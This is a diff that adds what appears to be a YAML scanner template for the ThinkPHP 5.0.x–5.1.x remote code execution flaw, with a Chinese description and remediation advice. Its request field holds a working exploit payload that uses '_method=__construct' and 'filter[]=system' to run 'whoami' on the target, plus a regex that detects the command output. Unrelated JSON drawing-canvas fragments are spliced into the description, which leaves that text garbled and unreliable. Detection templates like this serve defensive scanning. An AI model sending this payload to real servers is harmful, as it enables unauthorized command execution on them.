@@ -1,0 +1,72 @@
+Id:
+VulnIde: 'vuln-Tss-0055-2'
+Name: 'ThinkPHP 5 远程代码执行(表单伪装变量)'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/?s=index/index'
+    PostData: |-
+      s=whoami&_method=__construct&method=&filter[]=system
+      # ThinkPHP <= 5.0.23、5.1.0 <= 5.1.16
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)(^|[^a-z0-9_:\\])(nt authority\\(?:system|local service|network service)|[a-z][a-z0-9_.-]{1,31}\\(?:administrator|admin|system|user|root|guest|www-data|nobody))( |$|[^a-z0-9_.\\-])'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】漏洞概要
+
+  漏洞名称：ThinkPHP 5.0.x-5.1.x 远程代码执行漏洞
+
+  参考编号：无
+
+  威胁等级：严重
+
+  影响范围：ThinkPHP v5.0.x 
+
+  漏洞类型：远程代码执行漏洞
+
+  利用难度：容易
+
+
+  # ThinkPHP 
+
+  漏洞描述
+
+  2019 年 1 月 11 日，某安全团队公布了一篇 ThinkPHP 5.0.x 远程代码执行漏洞文档，公布了一个 ThinkPHP 5.0.x 远程代码执行漏洞。文章中的该漏洞与 2018 年 12 月的 ThinkPHP 5.0.* 远程代码执行漏洞原理相似，攻击者可利用该漏洞在一定条件下获取目标服务器的最高权限。后经研究，在一定条件下，ThinkPHP 5.1.x 版本也存在该漏洞，在满足条件的情况下，攻击者可利用该漏洞执行任意代码。
+
+  漏洞分析
+
+  环境搭建和前置分析这里就不多介绍了，这里直接开始读代码吧。
+
+  
+
+
+  ","shape":"rect","category":"basic","id":"a4199ca4-002b-4976-802c-6ba261c1cb23","x":1643.4992645306647,"y":1660.0516659037112,"width":1245.4038499516628,"height":2295.362875505516,"fill":{"color":"#E9F7E9"},"stroke":{"color":"transparent"},"rotate":0,"zIndex":0},{"type":"geometry","html":"
+
+  ","shape":"rect","category":"basic","id":"9e48f6a2-2bdb-4518-9638-352836854c17","x":791.0785884351913,"y":1660.0516659037107,"width":855.4563044897391,"height":643.823317881705,"fill":{"color":"#E6F4FC"},"stroke":{"color":"transparent"},"rotate":0,"zIndex":1},{"type":"geometry","html":"
+
+  ","shape":"rect","category":"basic","id":"24de3d0e-02a8-4aca-967e-3de11ab60632","x":800.6750113324501,"y":823.7085259056012,"width":763.0606572661554,"height":202.4863921607921,"zIndex":2,"fill":{"color":"#E6F4FC"},"stroke"
+  【判定依据】响应体出现 Windows `whoami` 的输出结构（`域\用户名`，如 `nt authority\system`、`xx\administrator`）——命令执行结果回显，是硬证据。
+  【已知边界】已用正则限定到真实账户名格式；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-2132）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://xxx/'
+PocType: yaml
+PocNum: 1
+Hash: ""
